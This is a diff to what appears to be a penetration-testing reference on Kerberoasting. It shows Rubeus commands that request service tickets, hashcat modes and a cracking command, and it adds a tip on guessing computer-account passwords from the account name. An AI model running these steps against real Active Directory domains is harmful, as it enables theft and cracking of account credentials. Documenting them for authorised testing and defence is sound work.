@@ -141,7 +141,8 @@ Rubeus.exe kerberoast /tgtdeleg                     # forces RC4 request even fo
 Rubeus.exe kerberoast /rc4opsec                     # only enumerates/roasts accounts lacking AES support
 ```
 Hashcat modes: `13100` (RC4/etype23), `19600` (AES128/etype17), `19700`
-(AES256/etype18). `hashcat -m 13100 roast.txt wordlist.txt`.
+(AES256/etype18). `hashcat -m 13100 roast.txt wordlist.txt`. A ticket for a computer's own account (its name ends
+in `$`) is worth one guess, that name in lower case without the `$`: leave it out of a word list's run.
 
 The hashcat mode is decided by the account and DC, not the tool: explicit AES-only
 `msDS-SupportedEncryptionTypes`, or no explicit value on a DC that now assumes AES-SHA1
